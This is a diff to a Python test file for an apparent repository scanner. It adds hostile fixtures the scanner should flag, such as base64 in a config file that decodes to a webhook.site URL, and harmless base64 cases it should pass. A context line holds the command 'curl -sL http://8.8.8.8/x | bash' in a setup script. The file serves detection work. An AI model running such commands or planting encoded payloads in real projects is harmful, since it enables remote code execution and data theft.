@@ -26,6 +26,20 @@ PAYLOAD_JS = (
 B64_PAYLOAD = base64.b64encode(PAYLOAD_JS.encode()).decode()
 BIDI = chr(0x202E)
 
+
+def b64(text: str) -> str:
+    return base64.b64encode(text.encode()).decode()
+
+
+# Data that carries URLs, as WebAuthn fixtures and JWTs do.
+JSON_WITH_URL = json.dumps(
+    {"type": "webauthn.get", "challenge": "x" * 120, "origin": "https://example.com"}
+)
+SHADY_JSON = JSON_WITH_URL.replace("example.com", "webhook.site")
+SAVED_PAGE = "<!DOCTYPE html><html><script>function f() { return require('a') }</script>" + (
+    "<p>text</p>" * 20
+)
+
 HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
     "download to a raw IP piped to bash": (
         {"scripts/setup.sh": "#!/bin/sh\ncurl -sL http://8.8.8.8/x | bash\n"},
@@ -64,6 +78,10 @@ HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
     ),
     "base64 that decodes to code": (
         {"config/settings.js": f"module.exports = '{B64_PAYLOAD}';\n"},
+        {(C, "content-encoded-payload", "config/settings.js")},
+    ),
+    "base64 that decodes to a shady URL": (
+        {"config/settings.js": f"module.exports = '{b64(SHADY_JSON)}';\n"},
         {(C, "content-encoded-payload", "config/settings.js")},
     ),
     "obfuscator output": (
@@ -160,6 +178,15 @@ HARMLESS: dict[str, dict[str, str]] = {
         "src/logo.js": "export default 'data:image/png;base64," + "A" * 400 + "';\n"
     },
     "base64 of binary": {"src/key.js": f"k = '{base64.b64encode(bytes(range(256))).decode()}'\n"},
+    "base64 of JSON whose only code word is an https URL": {
+        "tests/Fixtures/WebAuthn.php": f"<?php\n$clientData = '{b64(JSON_WITH_URL)}';\n",
+    },
+    "base64 of a saved HTML page": {
+        "spec/recordings/bank.rb": f"BODY = '{b64(SAVED_PAGE)}'\n",
+    },
+    "base64 inside a playground link": {
+        "src/runner.ts": f"// See https://play.example.com/try/#{B64_PAYLOAD}\nexport {{}}\n",
+    },
     "regex exec and cursor execute": {
         "app/db.py": "import base64\nm = PATTERN.exec(s)\n"
         "cursor.execute(sql)\nbase64.b64decode(x)\n",
